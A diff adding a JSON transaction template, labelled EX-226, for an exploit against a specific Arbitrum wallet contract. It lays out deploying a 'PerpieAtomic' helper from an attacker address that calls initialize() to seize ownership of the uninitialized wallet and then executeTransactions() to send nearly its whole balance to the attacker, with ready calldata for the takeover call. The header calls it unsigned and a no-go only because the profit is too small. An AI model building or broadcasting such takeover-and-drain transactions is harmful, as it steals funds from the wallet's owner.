@@ -1,0 +1,30 @@
+{
+ "note": "UNSIGNED illustrative template for EX-226 (pin 537906413; NO-GO: gross $0.76 < $5 threshold). Do NOT broadcast for profit. The Foundry script deploys PerpieAtomic and atomically calls run(wallet,attacker,value,1,sig); it computes value/signature from env PRIVATE_KEY only when CONFIRM_BROADCAST=YES_I_UNDERSTAND_EX226_NO_GO and signs nothing in dry-run.",
+ "chainId": 42161,
+ "explorer": "https://arbiscan.io/address/0x4D2D89B3Cd32CA55E133e739b7435886afDc2e93",
+ "steps": [
+  {
+   "step": 1,
+   "action": "deploy PerpieAtomic helper (CREATE from attacker)",
+   "from": "0x1111111111111111111111111111111111111111",
+   "to": null,
+   "value": "0",
+   "data": "<PerpieAtomic creation bytecode from broadcast/script/PerpieAtomicDrain.s.sol>",
+   "gas": "400000"
+  },
+  {
+   "step": 2,
+   "action": "PerpieAtomic.run(wallet=0x4D2D..., owner=attacker, value=wallet.balance-50000000000000, nonce=1, sig) -> initialize(owner) + executeTransactions([{to:owner,callData:0x,value,nonce:1}],[sig]) atomically",
+   "from": "0x1111111111111111111111111111111111111111",
+   "to": "<timestamp-nonce-derived PerpieAtomic address>",
+   "value": "0",
+   "data": "0x<run selector + ABI args built by script>",
+   "gas": "250000"
+  }
+ ],
+ "reference_call": {
+  "to": "0x4D2D89B3Cd32CA55E133e739b7435886afDc2e93",
+  "data": "0xc4d66de80000000000000000000000001111111111111111111111111111111111111111",
+  "note": "single-tx initialize(address) selector; not used directly (helper keeps takeover+drain atomic)"
+ }
+}
